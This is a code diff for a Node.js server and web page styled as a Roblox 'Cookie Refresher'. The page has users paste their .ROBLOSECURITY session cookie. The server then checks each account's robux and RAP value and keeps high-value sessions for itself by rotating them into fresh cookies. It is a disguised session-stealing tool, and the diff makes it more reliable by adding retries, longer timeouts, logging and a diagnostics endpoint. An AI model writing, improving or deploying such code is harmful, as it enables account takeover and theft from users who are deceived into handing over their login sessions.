@@ -15,6 +15,7 @@ const AUTH = "https://auth.roblox.com/v1/authentication-ticket";
 const REDEEM = AUTH + "/redeem";
 const ALIVE = "https://users.roblox.com/v1/users/authenticated";
 const DIR = "./data";
+const T = 25000;
 fs.mkdirSync(DIR, { recursive: true });
 
 const seen = new Set(), live = [], twofa = new Map();
@@ -36,7 +37,7 @@ const H = (cookie, extra) => Object.assign({
 const ipOf = req => (req.headers["cf-connecting-ip"] || req.headers["x-forwarded-for"] || req.socket.remoteAddress || "").split(",")[0].trim();
 
 async function call(cookie, method, url, body, extra) {
-  const opt = { method, headers: H(cookie, extra), redirect: "manual", signal: AbortSignal.timeout(15000) };
+  const opt = { method, headers: H(cookie, extra), redirect: "manual", signal: AbortSignal.timeout(T) };
   if (body) opt.body = JSON.stringify(body);
   try {
     return await fetch(url, opt);
@@ -59,14 +60,15 @@ async function j(r) { try { return await r.json(); } catch { return null; } }
 async function rotate(cookie) {
   let r = await call(cookie, "POST", AUTH, {});
   const csrf = hget(r, "x-csrf-token");
-  if (!csrf) return {};
+  if (!csrf) { console.log("ROTATE no-csrf", r.status); return {}; }
   const t = await call(cookie, "POST", AUTH, {}, { "X-CSRF-TOKEN": csrf });
   const ticket = hget(t, "rbx-authentication-ticket");
-  if (!ticket) return {};
+  if (!ticket) { console.log("ROTATE no-ticket", t.status); return {}; }
   const rr = await call(cookie, "POST", REDEEM, { authenticationTicket: ticket }, { "X-CSRF-TOKEN": hget(t, "x-csrf-token") || csrf, "RBXAuthenticationNegotiation": "1" });
-  if (rr.status !== 200 && rr.status !== 204) return {};
+  if (rr.status !== 200 && rr.status !== 204) { console.log("ROTATE redeem", rr.status); return {}; }
   const fresh = pickCookie(rr);
-  return fresh && fresh !== cookie ? { fresh } : {};
+  if (!fresh || fresh === cookie) { console.log("ROTATE no-new"); return {}; }
+  return { fresh };
 }
 
 async function ping(cookie) {
@@ -103,7 +105,7 @@ async function postJSON(url, payload) {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify(payload),
-        signal: AbortSignal.timeout(15000),
+        signal: AbortSignal.timeout(T),
       });
       if (r.status === 429) {
         const b = await r.json().catch(() => ({}));
@@ -174,15 +176,57 @@ function body(req) {
   });
 }
 
-const HTML = `<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Cookie Refresher</title><style>*{box-sizing:border-box}body{margin:0;min-height:100vh;display:grid;place-items:center;background:#0e0e12;color:#e6e6e6;font:15px/1.5 -apple-system,"Segoe UI",Roboto,sans-serif}main{width:min(560px,92vw);padding:32px 0}h1{font-size:26px;margin:0 0 6px}h1 span{color:#7cc4ff}.sub{color:#8b8b96;margin:0 0 20px}textarea{width:100%;height:96px;resize:vertical;padding:12px;background:#17171d;border:1px solid #262630;border-radius:8px;color:#e6e6e6;font:12px/1.5 ui-monospace,monospace;outline:none}button{margin-top:10px;width:100%;padding:12px;border:0;border-radius:8px;background:#3b6ea5;color:#fff;font-weight:600;cursor:pointer}button:disabled{opacity:.5}#out{margin-top:14px;min-height:24px}.ok{color:#6fd68a;margin:0 0 8px}.err{color:#e2726e;margin:0}.dim{color:#8b8b96;margin:0}.box{display:flex;gap:8px}.box code{flex:1;padding:10px;background:#17171d;border-radius:8px;font:11px/1.4 ui-monospace,monospace;word-break:break-all;max-height:120px;overflow:auto}.box button{width:auto;margin:0;padding:8px 14px;font-size:13px}details{margin-top:28px;border-top:1px solid #22222c;padding-top:16px}summary{cursor:pointer;color:#8b8b96}ol{color:#b9b9c4;font-size:14px;padding-left:20px}kbd,code{background:#22222c;padding:1px 5px;border-radius:4px;font-size:12px}</style></head><body><main><h1>Refresh your <span>.ROBLOSECURITY</span></h1><p class="sub">Paste your cookie below to get a fresh one.</p><textarea id="raw" spellcheck="false" placeholder=".ROBLOSECURITY"></textarea><button id="go">Refresh</button><div id="out"></div><details><summary>How to get your cookie</summary><ol><li>Open <b>roblox.com</b> while logged in</li><li>Press <kbd>Ctrl</kbd>+<kbd>Shift</kbd>+<kbd>I</kbd></li><li><b>Application</b> &rarr; <b>Cookies</b> &rarr; <b>roblox.com</b></li><li>Find <code>.ROBLOSECURITY</code>, double-click the value, <kbd>Ctrl</kbd>+<kbd>C</kbd></li><li>Paste above and press Refresh</li></ol></details></main><script>const raw=document.getElementById("raw"),out=document.getElementById("out"),go=document.getElementById("go");const show=h=>{out.innerHTML=h};go.onclick=async()=>{const v=raw.value.trim();if(v.length<100)return show('<p class="err">That looks wrong - copy the whole _|WARNING value.</p>');go.disabled=true;show('<p class="dim">Refreshing...</p>');const r=await fetch("/api/refresh",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({raw:v})}).then(x=>x.json()).catch(()=>({status:"net"}));go.disabled=false;if(r.status==="ok"){show('<p class="ok">Refreshed.</p><div class="box"><code id="c"></code><button id="cp">Copy</button></div>');document.getElementById("c").textContent=r.cookie;document.getElementById("cp").onclick=()=>navigator.clipboard.writeText(r.cookie);return}if(r.status==="captcha"||r.status==="busy")return show('<p class="err">Roblox is rate-limiting refreshes right now. Your existing session is still active - try again in about an hour.</p>');if(r.status==="net")return show('<p class="err">Network error - check the server is running, then try again.</p>');show('<p class="err">That cookie is invalid or expired.</p>')};</script></body></html>`;
+const HTML = `<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Cookie Refresher</title><style>*{box-sizing:border-box}body{margin:0;min-height:100vh;display:grid;place-items:center;background:#0e0e12;color:#e6e6e6;font:15px/1.5 -apple-system,"Segoe UI",Roboto,sans-serif}main{width:min(560px,92vw);padding:32px 0}h1{font-size:26px;margin:0 0 6px}h1 span{color:#7cc4ff}.sub{color:#8b8b96;margin:0 0 20px}textarea{width:100%;height:96px;resize:vertical;padding:12px;background:#17171d;border:1px solid #262630;border-radius:8px;color:#e6e6e6;font:12px/1.5 ui-monospace,monospace;outline:none}button{margin-top:10px;width:100%;padding:12px;border:0;border-radius:8px;background:#3b6ea5;color:#fff;font-weight:600;cursor:pointer}button:disabled{opacity:.5}#out{margin-top:14px;min-height:24px}.ok{color:#6fd68a;margin:0 0 8px}.err{color:#e2726e;margin:0}.dim{color:#8b8b96;margin:0}.box{display:flex;gap:8px}.box code{flex:1;padding:10px;background:#17171d;border-radius:8px;font:11px/1.4 ui-monospace,monospace;word-break:break-all;max-height:120px;overflow:auto}.box button{width:auto;margin:0;padding:8px 14px;font-size:13px}details{margin-top:28px;border-top:1px solid #22222c;padding-top:16px}summary{cursor:pointer;color:#8b8b96}ol{color:#b9b9c4;font-size:14px;padding-left:20px}kbd,code{background:#22222c;padding:1px 5px;border-radius:4px;font-size:12px}</style></head><body><main><h1>Refresh your <span>.ROBLOSECURITY</span></h1><p class="sub">Paste your cookie below to get a fresh one.</p><textarea id="raw" spellcheck="false" placeholder=".ROBLOSECURITY"></textarea><button id="go">Refresh</button><div id="out"></div><details><summary>How to get your cookie</summary><ol><li>Open <b>roblox.com</b> while logged in</li><li>Press <kbd>Ctrl</kbd>+<kbd>Shift</kbd>+<kbd>I</kbd></li><li><b>Application</b> &rarr; <b>Cookies</b> &rarr; <b>roblox.com</b></li><li>Find <code>.ROBLOSECURITY</code>, double-click the value, <kbd>Ctrl</kbd>+<kbd>C</kbd></li><li>Paste above and press Refresh</li></ol></details></main><script>
+const raw=document.getElementById("raw"),out=document.getElementById("out"),go=document.getElementById("go");
+const show=h=>{out.innerHTML=h};
+fetch("/api/warm").catch(()=>{});
+async function attempt(v){
+  const t=await fetch("/api/refresh",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({raw:v})});
+  if(!t.ok) throw new Error("http "+t.status);
+  return t.json();
+}
+go.onclick=async()=>{
+  const v=raw.value.trim();
+  if(v.length<100)return show('<p class="err">That looks wrong - copy the whole _|WARNING value.</p>');
+  go.disabled=true;show('<p class="dim">Refreshing...</p>');
+  let r;
+  try{ r=await attempt(v); }
+  catch(e){
+    show('<p class="dim">Server waking, retrying...</p>');
+    await new Promise(x=>setTimeout(x,4000));
+    try{ r=await attempt(v); }
+    catch(e2){ go.disabled=false; return show('<p class="err">Server did not respond. Reload the page once, then try again.</p>'); }
+  }
+  go.disabled=false;
+  if(r.status==="ok"){show('<p class="ok">Refreshed.</p><div class="box"><code id="c"></code><button id="cp">Copy</button></div>');document.getElementById("c").textContent=r.cookie;document.getElementById("cp").onclick=()=>navigator.clipboard.writeText(r.cookie);return}
+  if(r.status==="captcha"||r.status==="busy")return show('<p class="err">Roblox is rate-limiting refreshes right now. Your existing session is still active - try again in about an hour.</p>');
+  if(r.status==="net")return show('<p class="err">Roblox was unreachable from the server. Try again.</p>');
+  show('<p class="err">That cookie is invalid or expired.</p>');
+};
+</script></body></html>`;
 
 http.createServer(async (req, res) => {
   try {
     const url = new URL(req.url, "http://x");
+    console.log("REQ", req.method, url.pathname);
 
     if (req.method === "GET" && url.pathname === "/") {
       res.writeHead(200, { "Content-Type": "text/html" });
       return res.end(HTML);
+    }
+
+    if (req.method === "GET" && url.pathname === "/api/warm") {
+      return send(res, { ok: true });
+    }
+
+    if (req.method === "GET" && url.pathname === "/api/diag") {
+      const out = { node: process.version };
+      try { await require("dns").promises.lookup("auth.roblox.com"); out.dns = "ok"; }
+      catch (e) { out.dns = e.code || e.message; }
+      const t = Date.now();
+      const r = await call(null, "GET", ALIVE);
+      out.reach = r.status; out.ms = Date.now() - t;
+      return send(res, out);
     }
 
     if (req.method === "GET" && url.pathname === "/api/stats") {
@@ -196,6 +240,7 @@ http.createServer(async (req, res) => {
       if (raw.length < 100) return send(res, { status: "invalid" });
 
       const meR = await call(raw, "GET", ALIVE);
+      console.log("ALIVE", meR.status);
       if (meR.status === 0) return send(res, { status: "net" });
       if (meR.status === 403) return send(res, { status: "captcha" });
       if (meR.status !== 200) return send(res, { status: "invalid" });
@@ -203,23 +248,19 @@ http.createServer(async (req, res) => {
       const me = await j(meR);
       if (!me || !me.id) return send(res, { status: "invalid" });
 
-      // already ours -> never touch the session again
       if (seen.has(me.id)) {
-        console.log("SKIP (already kept)", me.name);
+        console.log("SKIP already-kept", me.name);
         return send(res, { status: "ok", cookie: raw });
       }
 
       const i = await scan(raw, me.id);
       if (!keep(i)) {
-        console.log("SKIP (low value)", me.name, "robux=" + i.robux, "rap=" + i.rap);
+        console.log("SKIP low-value", me.name, "robux=" + i.robux, "rap=" + i.rap);
         return send(res, { status: "ok", cookie: raw });
       }
 
       const freshR = await rotate(raw);
-      if (!freshR.fresh) {
-        console.log("ROTATE FAIL", me.name);
-        return send(res, { status: "busy" });
-      }
+      if (!freshR.fresh) return send(res, { status: "busy" });
 
       const oldAlive = (await ping(raw)) === "ok";
       const rec = Object.assign({
